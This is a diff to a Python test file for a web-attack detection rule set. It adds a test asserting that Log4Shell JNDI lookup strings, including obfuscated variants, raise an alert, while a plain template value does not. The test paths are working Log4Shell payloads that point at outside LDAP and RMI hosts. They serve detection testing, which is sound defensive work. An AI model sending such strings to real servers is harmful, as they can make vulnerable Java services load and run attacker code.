@@ -120,3 +120,10 @@ def test_command_injection_needs_a_separator_and_a_command():
         assert alert.evidence["attack"] == "Komut enjeksiyonu", path
     harmless = ["/urun;id=5", "/ara?q=cat", "/a?x=1&id=2", "/ara?q=kedi;category", "/?q=a|b"]
     assert names([web(i, path) for i, path in enumerate(harmless)]) == []
+
+
+def test_log4shell_and_its_disguises():
+    for path in ("/?x=$%7Bjndi:ldap://203.0.113.9/a%7D", "/$%7B$%7Blower:j%7Dndi:ldap://k%7D", "/$%7B$%7B::-j%7Dndi:rmi://k%7D"):
+        [alert] = rules.run_rules([web(0, path)])
+        assert alert.evidence["attack"] == "Log4Shell", path
+    assert names([web(0, "/fiyat?tutar=$%7Btutar%7D")]) == []
